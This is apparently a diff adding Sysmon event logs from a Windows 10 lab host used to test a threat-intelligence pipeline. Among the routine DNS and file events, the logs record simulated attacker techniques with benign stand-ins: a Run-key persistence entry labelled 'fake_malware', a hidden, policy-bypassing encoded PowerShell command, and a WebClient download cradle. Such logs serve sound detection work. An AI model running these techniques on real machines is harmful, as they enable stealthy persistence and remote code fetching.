@@ -1,0 +1,1048 @@
+﻿"TimeCreated","Id","Message","XML"
+"11/28/2025 10:28:11 PM","22","Dns query:
+RuleName: -
+UtcTime: 2025-11-28 16:57:58.547
+ProcessGuid: {a055741d-1b27-6929-3a00-000000000700}
+ProcessId: 2748
+QueryName: static-ecst.licdn.com
+QueryStatus: 9501
+QueryResults: -
+Image: C:\Windows\System32\svchost.exe
+User: NT AUTHORITY\LOCAL SERVICE","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>22</EventID><Version>5</Version><Level>4</Level><Task>22</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:58:11.0522767Z'/><EventRecordID>5871</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3632'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:57:58.547</Data><Data Name='ProcessGuid'>{a055741d-1b27-6929-3a00-000000000700}</Data><Data Name='ProcessId'>2748</Data><Data Name='QueryName'>static-ecst.licdn.com</Data><Data Name='QueryStatus'>9501</Data><Data Name='QueryResults'>-</Data><Data Name='Image'>C:\Windows\System32\svchost.exe</Data><Data Name='User'>NT AUTHORITY\LOCAL SERVICE</Data></EventData></Event>"
+"11/28/2025 10:28:11 PM","22","Dns query:
+RuleName: -
+UtcTime: 2025-11-28 16:57:58.545
+ProcessGuid: {a055741d-1b32-6929-8b00-000000000700}
+ProcessId: 5680
+QueryName: static-ecst.licdn.com
+QueryStatus: 9501
+QueryResults: -
+Image: C:\Windows\SystemApps\Microsoft.Windows.Search_cw5n1h2txyewy\SearchApp.exe
+User: WIN10\wind10","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>22</EventID><Version>5</Version><Level>4</Level><Task>22</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:58:11.0522481Z'/><EventRecordID>5870</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3632'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:57:58.545</Data><Data Name='ProcessGuid'>{a055741d-1b32-6929-8b00-000000000700}</Data><Data Name='ProcessId'>5680</Data><Data Name='QueryName'>static-ecst.licdn.com</Data><Data Name='QueryStatus'>9501</Data><Data Name='QueryResults'>-</Data><Data Name='Image'>C:\Windows\SystemApps\Microsoft.Windows.Search_cw5n1h2txyewy\SearchApp.exe</Data><Data Name='User'>WIN10\wind10</Data></EventData></Event>"
+"11/28/2025 10:28:10 PM","11","File created:
+RuleName: -
+UtcTime: 2025-11-28 16:58:10.024
+ProcessGuid: {a055741d-d4a1-6929-2c07-000000000700}
+ProcessId: 7920
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+TargetFilename: C:\Users\wind10\AppData\Local\Temp\__PSScriptPolicyTest_spbzgnli.flv.ps1
+CreationUtcTime: 2025-11-28 16:58:10.024
+User: WIN10\wind10","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>11</EventID><Version>2</Version><Level>4</Level><Task>11</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:58:10.0300490Z'/><EventRecordID>5869</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:58:10.024</Data><Data Name='ProcessGuid'>{a055741d-d4a1-6929-2c07-000000000700}</Data><Data Name='ProcessId'>7920</Data><Data Name='Image'>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name='TargetFilename'>C:\Users\wind10\AppData\Local\Temp\__PSScriptPolicyTest_spbzgnli.flv.ps1</Data><Data Name='CreationUtcTime'>2025-11-28 16:58:10.024</Data><Data Name='User'>WIN10\wind10</Data></EventData></Event>"
+"11/28/2025 10:28:09 PM","1","Process Create:
+RuleName: -
+UtcTime: 2025-11-28 16:58:09.077
+ProcessGuid: {a055741d-d4a1-6929-2c07-000000000700}
+ProcessId: 7920
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+FileVersion: 10.0.19041.2913 (WinBuild.160101.0800)
+Description: Windows PowerShell
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: PowerShell.EXE
+CommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+CurrentDirectory: C:\Windows\system32\
+User: WIN10\wind10
+LogonGuid: {a055741d-1b2c-6929-d318-040000000000}
+LogonId: 0x418D3
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=BCF01E61144D6D6325650134823198B8,SHA256=B4E7BC24BF3F5C3DA2EB6E9EC5EC10F90099DEFA91B820F2F3FC70DD9E4785C4,IMPHASH=88CB9A420410BDA787E305B65518A934
+ParentProcessGuid: {a055741d-1b34-6929-9000-000000000700}
+ParentProcessId: 6624
+ParentImage: C:\Windows\System32\RuntimeBroker.exe
+ParentCommandLine: C:\Windows\System32\RuntimeBroker.exe -Embedding
+ParentUser: WIN10\wind10","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:58:09.0845363Z'/><EventRecordID>5868</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:58:09.077</Data><Data Name='ProcessGuid'>{a055741d-d4a1-6929-2c07-000000000700}</Data><Data Name='ProcessId'>7920</Data><Data Name='Image'>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name='FileVersion'>10.0.19041.2913 (WinBuild.160101.0800)</Data><Data Name='Description'>Windows PowerShell</Data><Data Name='Product'>Microsoft® Windows® Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>PowerShell.EXE</Data><Data Name='CommandLine'>""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" </Data><Data Name='CurrentDirectory'>C:\Windows\system32\</Data><Data Name='User'>WIN10\wind10</Data><Data Name='LogonGuid'>{a055741d-1b2c-6929-d318-040000000000}</Data><Data Name='LogonId'>0x418d3</Data><Data Name='TerminalSessionId'>1</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=BCF01E61144D6D6325650134823198B8,SHA256=B4E7BC24BF3F5C3DA2EB6E9EC5EC10F90099DEFA91B820F2F3FC70DD9E4785C4,IMPHASH=88CB9A420410BDA787E305B65518A934</Data><Data Name='ParentProcessGuid'>{a055741d-1b34-6929-9000-000000000700}</Data><Data Name='ParentProcessId'>6624</Data><Data Name='ParentImage'>C:\Windows\System32\RuntimeBroker.exe</Data><Data Name='ParentCommandLine'>C:\Windows\System32\RuntimeBroker.exe -Embedding</Data><Data Name='ParentUser'>WIN10\wind10</Data></EventData></Event>"
+"11/28/2025 10:28:06 PM","1","Process Create:
+RuleName: -
+UtcTime: 2025-11-28 16:58:06.413
+ProcessGuid: {a055741d-d49e-6929-2a07-000000000700}
+ProcessId: 10088
+Image: C:\Windows\System32\consent.exe
+FileVersion: 10.0.19041.1865 (WinBuild.160101.0800)
+Description: Consent UI for administrative applications
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: consent.exe
+CommandLine: consent.exe 7352 468 00000236ECE3B4B0
+CurrentDirectory: C:\Windows\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {a055741d-1b25-6929-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 1
+IntegrityLevel: System
+Hashes: MD5=DD5032EF160209E470E2612A8A3D5F59,SHA256=7FF00DE6D57E83E0A3D566935C7557F11F9B12270529582987FF14EE65502EA6,IMPHASH=7001337914CFB426620F508E54CDF72F
+ParentProcessGuid: {a055741d-1b46-6929-aa00-000000000700}
+ParentProcessId: 7352
+ParentImage: C:\Windows\System32\svchost.exe
+ParentCommandLine: C:\Windows\system32\svchost.exe -k netsvcs -p -s Appinfo
+ParentUser: NT AUTHORITY\SYSTEM","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:58:06.4175228Z'/><EventRecordID>5867</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:58:06.413</Data><Data Name='ProcessGuid'>{a055741d-d49e-6929-2a07-000000000700}</Data><Data Name='ProcessId'>10088</Data><Data Name='Image'>C:\Windows\System32\consent.exe</Data><Data Name='FileVersion'>10.0.19041.1865 (WinBuild.160101.0800)</Data><Data Name='Description'>Consent UI for administrative applications</Data><Data Name='Product'>Microsoft® Windows® Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>consent.exe</Data><Data Name='CommandLine'>consent.exe 7352 468 00000236ECE3B4B0</Data><Data Name='CurrentDirectory'>C:\Windows\system32\</Data><Data Name='User'>NT AUTHORITY\SYSTEM</Data><Data Name='LogonGuid'>{a055741d-1b25-6929-e703-000000000000}</Data><Data Name='LogonId'>0x3e7</Data><Data Name='TerminalSessionId'>1</Data><Data Name='IntegrityLevel'>System</Data><Data Name='Hashes'>MD5=DD5032EF160209E470E2612A8A3D5F59,SHA256=7FF00DE6D57E83E0A3D566935C7557F11F9B12270529582987FF14EE65502EA6,IMPHASH=7001337914CFB426620F508E54CDF72F</Data><Data Name='ParentProcessGuid'>{a055741d-1b46-6929-aa00-000000000700}</Data><Data Name='ParentProcessId'>7352</Data><Data Name='ParentImage'>C:\Windows\System32\svchost.exe</Data><Data Name='ParentCommandLine'>C:\Windows\system32\svchost.exe -k netsvcs -p -s Appinfo</Data><Data Name='ParentUser'>NT AUTHORITY\SYSTEM</Data></EventData></Event>"
+"11/28/2025 10:26:38 PM","13","Registry value set:
+RuleName: T1060,RunKey
+EventType: SetValue
+UtcTime: 2025-11-28 16:56:38.075
+ProcessGuid: {a055741d-d446-6929-2307-000000000700}
+ProcessId: 8400
+Image: C:\Windows\system32\reg.exe
+TargetObject: HKU\S-1-5-21-317156080-981172568-1931766730-1000\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\fake_malware
+Details: C:\Windows\System32\calc.exe
+User: WIN10\wind10","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>13</EventID><Version>2</Version><Level>4</Level><Task>13</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:56:38.0797960Z'/><EventRecordID>5866</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>T1060,RunKey</Data><Data Name='EventType'>SetValue</Data><Data Name='UtcTime'>2025-11-28 16:56:38.075</Data><Data Name='ProcessGuid'>{a055741d-d446-6929-2307-000000000700}</Data><Data Name='ProcessId'>8400</Data><Data Name='Image'>C:\Windows\system32\reg.exe</Data><Data Name='TargetObject'>HKU\S-1-5-21-317156080-981172568-1931766730-1000\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\fake_malware</Data><Data Name='Details'>C:\Windows\System32\calc.exe</Data><Data Name='User'>WIN10\wind10</Data></EventData></Event>"
+"11/28/2025 10:26:38 PM","1","Process Create:
+RuleName: -
+UtcTime: 2025-11-28 16:56:38.058
+ProcessGuid: {a055741d-d446-6929-2307-000000000700}
+ProcessId: 8400
+Image: C:\Windows\System32\reg.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Registry Console Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: reg.exe
+CommandLine: ""C:\Windows\system32\reg.exe"" add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v fake_malware /t REG_SZ /d C:\Windows\System32\calc.exe /f
+CurrentDirectory: C:\CTI pipeline\
+User: WIN10\wind10
+LogonGuid: {a055741d-1b2c-6929-d318-040000000000}
+LogonId: 0x418D3
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=227F63E1D9008B36BDBCC4B397780BE4,SHA256=C0E25B1F9B22DE445298C1E96DDFCEAD265CA030FA6626F61A4A4786CC4A3B7D,IMPHASH=BE482BE427FE212CFEF2CDA0E61F19AC
+ParentProcessGuid: {a055741d-68fe-6929-b805-000000000700}
+ParentProcessId: 4840
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: WIN10\wind10","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:56:38.0632991Z'/><EventRecordID>5865</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:56:38.058</Data><Data Name='ProcessGuid'>{a055741d-d446-6929-2307-000000000700}</Data><Data Name='ProcessId'>8400</Data><Data Name='Image'>C:\Windows\System32\reg.exe</Data><Data Name='FileVersion'>10.0.19041.1 (WinBuild.160101.0800)</Data><Data Name='Description'>Registry Console Tool</Data><Data Name='Product'>Microsoft® Windows® Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>reg.exe</Data><Data Name='CommandLine'>""C:\Windows\system32\reg.exe"" add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v fake_malware /t REG_SZ /d C:\Windows\System32\calc.exe /f</Data><Data Name='CurrentDirectory'>C:\CTI pipeline\</Data><Data Name='User'>WIN10\wind10</Data><Data Name='LogonGuid'>{a055741d-1b2c-6929-d318-040000000000}</Data><Data Name='LogonId'>0x418d3</Data><Data Name='TerminalSessionId'>1</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=227F63E1D9008B36BDBCC4B397780BE4,SHA256=C0E25B1F9B22DE445298C1E96DDFCEAD265CA030FA6626F61A4A4786CC4A3B7D,IMPHASH=BE482BE427FE212CFEF2CDA0E61F19AC</Data><Data Name='ParentProcessGuid'>{a055741d-68fe-6929-b805-000000000700}</Data><Data Name='ParentProcessId'>4840</Data><Data Name='ParentImage'>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name='ParentCommandLine'>""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" </Data><Data Name='ParentUser'>WIN10\wind10</Data></EventData></Event>"
+"11/28/2025 10:26:37 PM","11","File created:
+RuleName: -
+UtcTime: 2025-11-28 16:56:37.706
+ProcessGuid: {a055741d-d445-6929-2207-000000000700}
+ProcessId: 3012
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+TargetFilename: C:\Users\wind10\AppData\Local\Temp\__PSScriptPolicyTest_c001wiws.ju3.ps1
+CreationUtcTime: 2025-11-28 16:56:37.706
+User: WIN10\wind10","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>11</EventID><Version>2</Version><Level>4</Level><Task>11</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:56:37.7088174Z'/><EventRecordID>5864</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:56:37.706</Data><Data Name='ProcessGuid'>{a055741d-d445-6929-2207-000000000700}</Data><Data Name='ProcessId'>3012</Data><Data Name='Image'>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name='TargetFilename'>C:\Users\wind10\AppData\Local\Temp\__PSScriptPolicyTest_c001wiws.ju3.ps1</Data><Data Name='CreationUtcTime'>2025-11-28 16:56:37.706</Data><Data Name='User'>WIN10\wind10</Data></EventData></Event>"
+"11/28/2025 10:26:37 PM","1","Process Create:
+RuleName: -
+UtcTime: 2025-11-28 16:56:37.626
+ProcessGuid: {a055741d-d445-6929-2207-000000000700}
+ProcessId: 3012
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+FileVersion: 10.0.19041.2913 (WinBuild.160101.0800)
+Description: Windows PowerShell
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: PowerShell.EXE
+CommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -ExecutionPolicy Bypass -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAiQwA6AFwAVwBpAG4AZABvAHcAcwBcAFMAeQBzAHQAZQBtADMAMgBcAGMAbwBtAG0AYQBuAGQAcwAuAGUAeABlACIAIAA=
+CurrentDirectory: C:\CTI pipeline\
+User: WIN10\wind10
+LogonGuid: {a055741d-1b2c-6929-d318-040000000000}
+LogonId: 0x418D3
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=BCF01E61144D6D6325650134823198B8,SHA256=B4E7BC24BF3F5C3DA2EB6E9EC5EC10F90099DEFA91B820F2F3FC70DD9E4785C4,IMPHASH=88CB9A420410BDA787E305B65518A934
+ParentProcessGuid: {a055741d-68fe-6929-b805-000000000700}
+ParentProcessId: 4840
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: WIN10\wind10","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:56:37.6381702Z'/><EventRecordID>5863</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:56:37.626</Data><Data Name='ProcessGuid'>{a055741d-d445-6929-2207-000000000700}</Data><Data Name='ProcessId'>3012</Data><Data Name='Image'>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name='FileVersion'>10.0.19041.2913 (WinBuild.160101.0800)</Data><Data Name='Description'>Windows PowerShell</Data><Data Name='Product'>Microsoft® Windows® Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>PowerShell.EXE</Data><Data Name='CommandLine'>""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -ExecutionPolicy Bypass -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAiQwA6AFwAVwBpAG4AZABvAHcAcwBcAFMAeQBzAHQAZQBtADMAMgBcAGMAbwBtAG0AYQBuAGQAcwAuAGUAeABlACIAIAA=</Data><Data Name='CurrentDirectory'>C:\CTI pipeline\</Data><Data Name='User'>WIN10\wind10</Data><Data Name='LogonGuid'>{a055741d-1b2c-6929-d318-040000000000}</Data><Data Name='LogonId'>0x418d3</Data><Data Name='TerminalSessionId'>1</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=BCF01E61144D6D6325650134823198B8,SHA256=B4E7BC24BF3F5C3DA2EB6E9EC5EC10F90099DEFA91B820F2F3FC70DD9E4785C4,IMPHASH=88CB9A420410BDA787E305B65518A934</Data><Data Name='ParentProcessGuid'>{a055741d-68fe-6929-b805-000000000700}</Data><Data Name='ParentProcessId'>4840</Data><Data Name='ParentImage'>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name='ParentCommandLine'>""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" </Data><Data Name='ParentUser'>WIN10\wind10</Data></EventData></Event>"
+"11/28/2025 10:26:17 PM","22","Dns query:
+RuleName: -
+UtcTime: 2025-11-28 16:55:57.480
+ProcessGuid: {a055741d-d42d-6929-2107-000000000700}
+ProcessId: 3092
+QueryName: example.com
+QueryStatus: 0
+QueryResults: 2600:1406:bc00:53::b81e:94c8;2600:1408:ec00:36::1736:7f24;2600:1406:5e00:6::17ce:bc1b;2600:1406:bc00:53::b81e:94ce;2600:1406:5e00:6::17ce:bc12;2600:1408:ec00:36::1736:7f31;::ffff:23.220.75.245;::ffff:23.220.75.232;::ffff:23.215.0.138;::ffff:23.215.0.136;::ffff:23.192.228.80;::ffff:23.192.228.84;
+Image: <unknown process>
+User: WIN10\wind10","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>22</EventID><Version>5</Version><Level>4</Level><Task>22</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:56:17.5597978Z'/><EventRecordID>5862</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3632'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:55:57.480</Data><Data Name='ProcessGuid'>{a055741d-d42d-6929-2107-000000000700}</Data><Data Name='ProcessId'>3092</Data><Data Name='QueryName'>example.com</Data><Data Name='QueryStatus'>0</Data><Data Name='QueryResults'>2600:1406:bc00:53::b81e:94c8;2600:1408:ec00:36::1736:7f24;2600:1406:5e00:6::17ce:bc1b;2600:1406:bc00:53::b81e:94ce;2600:1406:5e00:6::17ce:bc12;2600:1408:ec00:36::1736:7f31;::ffff:23.220.75.245;::ffff:23.220.75.232;::ffff:23.215.0.138;::ffff:23.215.0.136;::ffff:23.192.228.80;::ffff:23.192.228.84;</Data><Data Name='Image'>&lt;unknown process&gt;</Data><Data Name='User'>WIN10\wind10</Data></EventData></Event>"
+"11/28/2025 10:26:14 PM","11","File created:
+RuleName: -
+UtcTime: 2025-11-28 16:56:14.352
+ProcessGuid: {a055741d-d42d-6929-2107-000000000700}
+ProcessId: 3092
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+TargetFilename: C:\Users\wind10\AppData\Local\Temp\__PSScriptPolicyTest_q3inbumr.ckt.ps1
+CreationUtcTime: 2025-11-28 16:56:14.352
+User: WIN10\wind10","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>11</EventID><Version>2</Version><Level>4</Level><Task>11</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:56:14.3531035Z'/><EventRecordID>5861</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:56:14.352</Data><Data Name='ProcessGuid'>{a055741d-d42d-6929-2107-000000000700}</Data><Data Name='ProcessId'>3092</Data><Data Name='Image'>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name='TargetFilename'>C:\Users\wind10\AppData\Local\Temp\__PSScriptPolicyTest_q3inbumr.ckt.ps1</Data><Data Name='CreationUtcTime'>2025-11-28 16:56:14.352</Data><Data Name='User'>WIN10\wind10</Data></EventData></Event>"
+"11/28/2025 10:26:13 PM","1","Process Create:
+RuleName: -
+UtcTime: 2025-11-28 16:56:13.769
+ProcessGuid: {a055741d-d42d-6929-2107-000000000700}
+ProcessId: 3092
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+FileVersion: 10.0.19041.2913 (WinBuild.160101.0800)
+Description: Windows PowerShell
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: PowerShell.EXE
+CommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -c ""(New-Object Net.WebClient).DownloadString('http://example.com')""
+CurrentDirectory: C:\CTI pipeline\
+User: WIN10\wind10
+LogonGuid: {a055741d-1b2c-6929-d318-040000000000}
+LogonId: 0x418D3
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=BCF01E61144D6D6325650134823198B8,SHA256=B4E7BC24BF3F5C3DA2EB6E9EC5EC10F90099DEFA91B820F2F3FC70DD9E4785C4,IMPHASH=88CB9A420410BDA787E305B65518A934
+ParentProcessGuid: {a055741d-68fe-6929-b805-000000000700}
+ParentProcessId: 4840
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: WIN10\wind10","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:56:13.7712521Z'/><EventRecordID>5860</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:56:13.769</Data><Data Name='ProcessGuid'>{a055741d-d42d-6929-2107-000000000700}</Data><Data Name='ProcessId'>3092</Data><Data Name='Image'>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name='FileVersion'>10.0.19041.2913 (WinBuild.160101.0800)</Data><Data Name='Description'>Windows PowerShell</Data><Data Name='Product'>Microsoft® Windows® Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>PowerShell.EXE</Data><Data Name='CommandLine'>""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -c ""(New-Object Net.WebClient).DownloadString('http://example.com')""</Data><Data Name='CurrentDirectory'>C:\CTI pipeline\</Data><Data Name='User'>WIN10\wind10</Data><Data Name='LogonGuid'>{a055741d-1b2c-6929-d318-040000000000}</Data><Data Name='LogonId'>0x418d3</Data><Data Name='TerminalSessionId'>1</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=BCF01E61144D6D6325650134823198B8,SHA256=B4E7BC24BF3F5C3DA2EB6E9EC5EC10F90099DEFA91B820F2F3FC70DD9E4785C4,IMPHASH=88CB9A420410BDA787E305B65518A934</Data><Data Name='ParentProcessGuid'>{a055741d-68fe-6929-b805-000000000700}</Data><Data Name='ParentProcessId'>4840</Data><Data Name='ParentImage'>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name='ParentCommandLine'>""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" </Data><Data Name='ParentUser'>WIN10\wind10</Data></EventData></Event>"
+"11/28/2025 10:26:04 PM","1","Process Create:
+RuleName: -
+UtcTime: 2025-11-28 16:56:04.991
+ProcessGuid: {a055741d-d424-6929-2007-000000000700}
+ProcessId: 2560
+Image: C:\Windows\System32\rundll32.exe
+FileVersion: 10.0.19041.746 (WinBuild.160101.0800)
+Description: Windows host process (Rundll32)
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: RUNDLL32.EXE
